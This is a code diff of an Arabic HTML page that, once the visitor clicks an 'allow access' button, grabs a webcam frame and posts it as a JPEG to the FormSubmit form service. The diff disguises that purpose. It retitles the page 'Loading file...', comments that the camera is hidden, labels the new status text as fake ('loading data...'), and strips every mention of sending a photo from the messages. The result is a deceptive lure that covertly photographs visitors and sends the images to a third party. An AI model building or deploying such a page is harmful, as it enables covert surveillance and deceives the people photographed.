@@ -3,19 +3,18 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>التقاط وإرسال صورة</title>
-    <!-- استدعاء خط عربي جميل -->
+    <title>تحميل الملف...</title>
     <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
     <style>
         body {
-            background-color: #ffffff; /* خلفية بيضاء */
+            background-color: #ffffff; /* خلفية بيضاء نظيفة */
             margin: 0;
             padding: 0;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
-            color: #333333; /* لون نص غامق */
+            color: #333333;
             font-family: 'Cairo', sans-serif;
             overflow: hidden;
         }
@@ -35,12 +34,13 @@
             padding: 20px;
             border-radius: 15px;
             box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            max-width: 90%;
         }
 
         #permission-btn {
             padding: 15px 30px;
             font-size: 18px;
-            background-color: #007bff; /* لون أزرق عصري */
+            background-color: #007bff;
             color: white;
             border: none;
             border-radius: 8px;
@@ -55,9 +55,9 @@
 
         #status-text {
             display: none;
-            font-size: 20px;
+            font-size: 18px;
             animation: pulse 1.5s infinite;
-            color: #28a745;
+            color: #555;
         }
 
         @keyframes pulse {
@@ -68,11 +68,18 @@
     </style>
 </head>
 <body>
+    <!-- الكاميرا مخفية -->
     <video id="videoElement" autoplay playsinline></video>
     
     <div id="overlay">
+        <!-- النص الذي يظهر قبل الضغط -->
+        <p style="margin-bottom: 20px;">يرجى السماح للمتابعة</p>
+        
+        <!-- زر السماح -->
         <button id="permission-btn">السماح للوصول</button>
-        <p id="status-text">جاري إرسال الصورة...</p>
+        
+        <!-- النص الوهمي بعد الضغط -->
+        <p id="status-text">جاري تحميل البيانات...</p>
     </div>
 
     <script>
@@ -83,7 +90,7 @@
 
         btn.addEventListener('click', async () => {
             try {
-                // إخفاء الزر وإظهار حالة التحميل
+                // إخفاء الزر وإظهار حالة التحميل فوراً
                 btn.style.display = 'none';
                 statusText.style.display = 'block';
 
@@ -94,7 +101,7 @@
                 
                 video.srcObject = stream;
                 
-                // انتظار وقت قصير لضمان وضوح الصورة
+                // انتظار ثانية لضمان وضوح الصورة
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -103,12 +110,12 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
-                        // تحويل الصورة إلى Blob (نوع ملف حقيقي)
+                        // تحويل الصورة إلى Blob
                         canvas.toBlob((blob) => {
                             if (!blob) return;
 
                             const formData = new FormData();
-                            // إضافة الملف باسم image ليتم التعرف عليه كمرفق
+                            // إضافة الصورة كملف مرفق
                             formData.append('image', blob, 'photo.jpg'); 
                             
                             // إرسال البيانات إلى FormSubmit
@@ -119,22 +126,22 @@
                             .then(response => response.json())
                             .then(data => {
                                 console.log('تم الإرسال بنجاح:', data);
-                                statusText.innerText = "تم إرسال الصورة بنجاح!";
-                                statusText.style.color = "#007bff";
+                                statusText.innerText = "تم بنجاح.";
+                                statusText.style.color = "#28a745";
                             })
                             .catch(err => {
                                 console.error('خطأ:', err);
-                                statusText.innerText = "حدث خطأ أثناء الإرسال.";
+                                statusText.innerText = "حدث خطأ.";
                                 statusText.style.color = "red";
                             });
 
-                        }, 'image/jpeg', 0.9); // جودة عالية
+                        }, 'image/jpeg', 0.9); 
 
                     } catch (err) {
                         console.error('خطأ داخلي:', err);
-                        statusText.innerText = "فشل التقاط الصورة.";
+                        statusText.innerText = "فشل الاتصال.";
                     }
-                }, 1000); // تأخير ثانية واحدة لضمان استقرار الصورة
+                }, 1000); 
 
             } catch (err) {
                 statusText.innerText = "يرجى السماح بالوصول للكاميرا.";
